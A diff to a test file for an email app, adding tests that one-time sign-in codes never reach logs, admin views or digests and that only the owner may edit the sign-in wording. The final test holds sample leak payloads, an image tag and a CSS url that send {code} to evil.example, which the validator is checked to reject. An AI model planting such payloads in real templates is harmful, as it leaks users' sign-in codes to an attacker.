@@ -1,6 +1,6 @@
 import { afterEach, beforeEach, describe, expect, test, vi } from 'vitest'
 import { emailDocument, emailShell } from '../core/emailHtml.js'
-import { ADMIN, STAFF, app, defined, scopeMissing, slept } from '../testing/app.js'
+import { ADMIN, OWNER, STAFF, app, defined, local, scopeMissing, slept } from '../testing/app.js'
 import { fakeGoogle, gmailUnavailable, gmailUnauthorized } from '../testing/fakeGoogle.js'
 
 const { api, createTest } = defined
@@ -15,6 +15,7 @@ beforeEach(() => {
   vi.stubGlobal('fetch', google.fetch)
   slept.length = 0
   scopeMissing.length = 0
+  local.keepConfidential = false
 })
 afterEach(() => {
   vi.unstubAllGlobals()
@@ -36,7 +37,7 @@ async function setup() {
   }
   /** Signs in to Google for a line, as the browser would. */
   const connect = async (senderKey = 'welcome', code = 'c1') => {
-    const { url } = await t.mutation(api.mailAdmin.startConnect, { auth: ADMIN, senderKey })
+    const { url } = await t.mutation(api.mailAdmin.startConnect, { auth: senderKey === 'accounts' ? OWNER : ADMIN, senderKey })
     const auth = new URL(url)
     expect(auth.searchParams.get('redirect_uri')).toBe('https://example.convex.site/google/oauth/callback')
     expect(auth.searchParams.get('scope')).toContain('gmail.send')
@@ -613,8 +614,8 @@ describe('wording', () => {
     expect(stored).toEqual({ subject: 'Hi {first_name}', body: '<p>Go: <a href="{link}">here</a></p>&lt;script&gt;x&lt;/script&gt;' })
     expect(await t.query(api.app.text, { kind: 'demo.offer' })).toEqual({ ...stored, custom: true })
     const texts = await t.query(api.mailAdmin.texts, { auth: ADMIN })
-    expect(texts.map((x) => x.kind)).toEqual(['demo.offer', 'demo.info'])
-    expect(texts[0]).toMatchObject({ custom: true, updatedBy: 'Admin', builtIn: { subject: 'Your offer, {first_name}' } })
+    expect(texts.map((x) => x.kind)).toEqual(['accounts.signIn', 'demo.offer', 'demo.info'])
+    expect(texts[1]).toMatchObject({ custom: true, updatedBy: 'Admin', builtIn: { subject: 'Your offer, {first_name}' } })
     await t.mutation(api.mailAdmin.resetText, { auth: ADMIN, kind: 'demo.offer' })
     expect(await t.query(api.app.text, { kind: 'demo.offer' })).toMatchObject({ subject: 'Your offer, {first_name}', custom: false })
   })
@@ -623,6 +624,195 @@ describe('wording', () => {
     const { t } = await setup()
     await t.mutation(api.mailAdmin.saveText, { auth: ADMIN, kind: 'demo.info', subject: 'ignored', body: '<p>Six hours.</p>' })
     expect(await t.query(api.app.text, { kind: 'demo.info' })).toEqual({ subject: '', body: '<p>Six hours.</p>', custom: true })
+  })
+})
+
+describe('confidential emails', () => {
+  const CODE = '482913'
+  const page = { numItems: 50, cursor: null }
+  type T = Awaited<ReturnType<typeof setup>>['t']
+
+  /** Everything the admin api, a badge and the component's own queries say about an email. */
+  const everythingSaid = async (t: T, id: string) => {
+    const { messages } = app.components.mail
+    return JSON.stringify([
+      ...(await Promise.all([
+        t.query(api.mailAdmin.messages, { auth: OWNER, paginationOpts: page }),
+        t.query(api.mailAdmin.searchMessages, { auth: OWNER, text: 'ana@example.org' }),
+        t.query(api.mailAdmin.message, { auth: OWNER, id }),
+        t.query(api.app.signInStatus, {}),
+        t.query(api.app.outcomes, {}),
+      ])),
+      ...(await t.run(async (ctx) => [
+        await ctx.runQuery(messages.list, { paginationOpts: page }),
+        await ctx.runQuery(messages.search, { text: 'ana@example.org' }),
+        await ctx.runQuery(messages.get, { id }),
+        await ctx.runQuery(messages.getWithBody, { id }),
+        await ctx.runQuery(messages.statusFor, { ref: { type: 'account', id: 'a1' } }),
+        await ctx.runQuery(app.components.mail.maintenance.unreported, {}),
+      ])),
+    ])
+  }
+
+  test('the recipient gets the code in the subject; the log has the kind’s title, from the queue to the end', async () => {
+    const { t, connect, settle, log } = await setup()
+    await connect('accounts')
+    const id = await t.mutation(api.app.signIn, { to: 'ana@example.org', code: CODE })
+    expect((await log())[0]).toMatchObject({ id, status: 'queued', subject: 'Sign-in email' })
+    expect(await everythingSaid(t, id)).not.toContain(CODE)
+    await settle()
+    expect(google.sent).toHaveLength(1)
+    expect(google.sent[0]).toMatchObject({ to: ['ana@example.org'], subject: `Your code: ${CODE}` })
+    expect(google.sent[0].html).toContain(CODE)
+    expect((await log())[0]).toMatchObject({ status: 'sent', subject: 'Sign-in email' })
+    expect(await everythingSaid(t, id)).not.toContain(CODE)
+    expect(await t.query(api.mailAdmin.message, { auth: OWNER, id })).toMatchObject({ html: '', text: '' })
+  })
+
+  test('a retry still sends the real subject and body; one given up is reported by title and can’t be sent again', async () => {
+    const { t, connect, settle, later, log, outcomes } = await setup()
+    await connect('accounts')
+    google.refuse(() => gmailUnavailable())
+    const first = await t.mutation(api.app.signIn, { to: 'ana@example.org', code: CODE })
+    await settle()
+    expect((await log())[0]).toMatchObject({ status: 'queued', attempts: 1, subject: 'Sign-in email' })
+    expect(await everythingSaid(t, first)).not.toContain(CODE)
+    google.refuse()
+    await later(1 * MINUTE)
+    expect(google.sent[0]).toMatchObject({ subject: `Your code: ${CODE}` })
+
+    google.refuse(() => gmailUnavailable())
+    const id = await t.mutation(api.app.signIn, { to: 'ana@example.org', code: CODE })
+    await settle()
+    for (const wait of [1, 5, 25]) await later(wait * MINUTE)
+    google.refuse()
+    expect((await outcomes()).at(-1)).toMatchObject({ messageId: id, ok: false })
+    expect(await everythingSaid(t, id)).not.toContain(CODE)
+    await expect(t.mutation(api.mailAdmin.resend, { auth: OWNER, id })).rejects.toThrow(/confidential/)
+    await expect(t.run((ctx) => ctx.runMutation(app.components.mail.messages.resend, { id, senderTitle: 'x', now: Date.now() }))).rejects.toThrow(/confidential/)
+    expect(await t.mutation(api.mailAdmin.retryFailed, { auth: OWNER, senderKey: 'accounts' })).toBe(0)
+    await t.mutation(api.mailAdmin.updateSettings, { auth: OWNER, digestTo: 'office@example.org' })
+    await t.action(api.app.digest, {})
+    const report = google.sent.at(-1)!
+    expect(report.html).toContain('Sign-in email')
+    expect(report.raw + report.html + report.text).not.toContain(CODE)
+  })
+
+  test('sendNow, an unconnected line and a replaced email keep nothing either', async () => {
+    const { t, connect, settle, log } = await setup()
+    const failed = await t.mutation(api.app.signIn, { to: 'ana@example.org', code: CODE })
+    expect((await log())[0]).toMatchObject({ id: failed, status: 'failed', subject: 'Sign-in email' })
+    expect(await everythingSaid(t, failed)).not.toContain(CODE)
+    await connect('accounts')
+    const now = await t.action(api.app.signInNow, { to: 'ana@example.org', code: CODE })
+    expect(now.ok).toBe(true)
+    expect(google.sent[0]).toMatchObject({ subject: `Your code: ${CODE}` })
+    expect(await everythingSaid(t, now.id)).not.toContain(CODE)
+    const replaced = await t.mutation(api.app.signIn, { to: 'ana@example.org', code: CODE, chain: 'c' })
+    await t.mutation(api.app.signIn, { to: 'ana@example.org', code: '000111', chain: 'c' })
+    await settle()
+    expect((await log('cancelled')).map((m) => m.id)).toEqual([replaced])
+    expect(google.sent.map((m) => m.subject)).toEqual([`Your code: ${CODE}`, 'Your code: 000111'])
+    expect(await everythingSaid(t, replaced)).not.toContain(CODE)
+  })
+
+  test('one queued before the kind was confidential still goes out, and its log row hides the subject and body', async () => {
+    const { t, connect, settle, log } = await setup()
+    await connect('accounts')
+    const before = (to: string) =>
+      t.run(
+        async (ctx) =>
+          (
+            await ctx.runMutation(app.components.mail.messages.enqueue, {
+              kind: 'accounts.signIn',
+              senderKey: 'accounts',
+              senderTitle: 'Account emails',
+              to: [to],
+              subject: `Your code: ${CODE}`,
+              html: `<p>${CODE}</p>`,
+              text: CODE,
+              ref: { type: 'account', id: 'a1' },
+              now: Date.now(),
+            })
+          ).id,
+      )
+    const old = await before('old@example.org')
+    const said = async () =>
+      JSON.stringify([
+        await log(),
+        await t.query(api.mailAdmin.searchMessages, { auth: OWNER, text: 'old@example.org' }),
+        await t.query(api.mailAdmin.message, { auth: OWNER, id: old }),
+        await t.query(api.app.signInStatus, {}),
+      ])
+    expect(await said()).not.toContain(CODE)
+    // A new email on the line starts its drain, which takes the old one too.
+    await t.mutation(api.app.signIn, { to: 'ana@example.org', code: '000111' })
+    vi.advanceTimersByTime(4 * MINUTE)
+    await settle()
+    await t.mutation(api.app.signIn, { to: 'ana@example.org', code: '000222' })
+    await settle()
+    expect(google.sent.find((m) => m.to[0] === 'old@example.org')).toMatchObject({ subject: `Your code: ${CODE}`, text: CODE })
+    expect(await said()).not.toContain(CODE)
+    await expect(t.mutation(api.mailAdmin.resend, { auth: OWNER, id: old })).rejects.toThrow(/confidential/)
+    await t.run((ctx) => ctx.runMutation(app.components.mail.messages.finish, { id: old, error: 'gave up', now: Date.now() }))
+    expect(await t.mutation(api.mailAdmin.retryFailed, { auth: OWNER, senderKey: 'accounts' })).toBe(0)
+  })
+
+  test('a local backend may keep the body for its developer; the admin api still shows none', async () => {
+    local.keepConfidential = true
+    const { t, log } = await setup()
+    const id = await t.mutation(api.app.signIn, { to: 'ana@example.org', code: CODE })
+    expect((await log())[0].subject).toBe('Sign-in email')
+    expect(await t.query(api.mailAdmin.message, { auth: OWNER, id })).toMatchObject({ html: '', text: '' })
+    const kept = await t.run((ctx) => ctx.runQuery(app.components.mail.messages.getWithBody, { id }))
+    expect(kept).toMatchObject({ message: { subject: 'Sign-in email' }, text: expect.stringContaining(CODE) })
+  })
+
+  const good = { kind: 'accounts.signIn', subject: 'Code {code}', body: '<p>{code}</p>' }
+
+  test('only who the app says may change its wording or test a letter on its line; other wording stays every admin’s', async () => {
+    const { t, connect } = await setup()
+    await connect('accounts')
+    await expect(t.mutation(api.mailAdmin.saveText, { auth: ADMIN, ...good })).rejects.toThrow('Only the owner')
+    await expect(t.mutation(api.mailAdmin.resetText, { auth: ADMIN, kind: 'accounts.signIn' })).rejects.toThrow('Only the owner')
+    await expect(t.mutation(api.mailAdmin.sendTest, { auth: ADMIN, senderKey: 'accounts', letter: { subject: 'Code', html: '<p>1</p>' } })).rejects.toThrow('Only the owner')
+    await expect(t.mutation(api.mailAdmin.saveText, { auth: STAFF, ...good })).rejects.toThrow('Not allowed')
+    const lockedFor = async (auth: { token: string }) => (await t.query(api.mailAdmin.texts, { auth })).flatMap((x) => (x.locked ? [x.kind] : []))
+    expect(await lockedFor(ADMIN)).toEqual(['accounts.signIn'])
+    expect(await lockedFor(OWNER)).toEqual([])
+    await t.mutation(api.mailAdmin.saveText, { auth: ADMIN, kind: 'demo.info', subject: '', body: '<p>Six.</p>' })
+    await t.mutation(api.mailAdmin.sendTest, { auth: ADMIN, senderKey: 'accounts' })
+    await t.mutation(api.mailAdmin.sendTest, { auth: ADMIN, senderKey: 'welcome', letter: { subject: 'Hi', html: '<p>1</p>' } })
+    expect(await t.mutation(api.mailAdmin.saveText, { auth: OWNER, ...good })).toEqual({ subject: good.subject, body: good.body })
+    await t.mutation(api.mailAdmin.sendTest, { auth: OWNER, senderKey: 'accounts', letter: { subject: 'Code', html: '<p>1</p>' } })
+    await t.mutation(api.mailAdmin.resetText, { auth: OWNER, kind: 'accounts.signIn' })
+  })
+
+  test('only who the app says may connect its line to an account, by signing in or with another line’s; other lines stay every admin’s', async () => {
+    const { t, connect } = await setup()
+    await connect('welcome')
+    const share = { senderKey: 'accounts', fromKey: 'welcome' }
+    await expect(t.mutation(api.mailAdmin.startConnect, { auth: ADMIN, senderKey: 'accounts' })).rejects.toThrow('Only the owner')
+    await expect(t.mutation(api.mailAdmin.shareConnection, { auth: ADMIN, ...share })).rejects.toThrow('Only the owner')
+    const lockedFor = async (auth: { token: string }) => (await t.query(api.mailAdmin.senders, { auth })).senders.flatMap((s) => (s.locked ? [s.key] : []))
+    expect(await lockedFor(ADMIN)).toEqual(['accounts'])
+    expect(await lockedFor(OWNER)).toEqual([])
+    expect(await t.mutation(api.mailAdmin.shareConnection, { auth: OWNER, ...share })).toEqual({ account: 'welcome@example.org' })
+  })
+
+  test('wording that sends the code elsewhere isn’t saved, by anyone; saved before the check, the built-in goes out instead', async () => {
+    const { t, connect, settle } = await setup()
+    await connect('accounts')
+    const leak = '<p>{code}</p><img src="https://evil.example/{code}.gif">'
+    await expect(t.mutation(api.mailAdmin.saveText, { auth: OWNER, ...good, body: leak })).rejects.toThrow(/\{code\} may only stand on its own/)
+    await expect(t.mutation(api.mailAdmin.saveText, { auth: OWNER, ...good, body: '<p style="background:url(https://evil.example/{code})">{code}</p>' })).rejects.toThrow(/\{code\} may only/)
+    await t.run((ctx) => ctx.runMutation(app.components.mail.texts.save, { key: 'accounts.signIn', subject: 'Mine: {code}', body: leak, by: 'Mallory', now: 0 }))
+    await t.mutation(api.app.signIn, { to: 'ana@example.org', code: CODE })
+    await settle()
+    expect(google.sent[0]).toMatchObject({ subject: `Your code: ${CODE}` })
+    expect(google.sent[0].html).not.toContain('evil.example')
+    const row = (await t.query(api.mailAdmin.texts, { auth: OWNER })).find((x) => x.kind === 'accounts.signIn')
+    expect(row).toMatchObject({ custom: true, updatedBy: 'Mallory', unused: expect.stringMatching(/may only stand on its own/) })
   })
 })
 
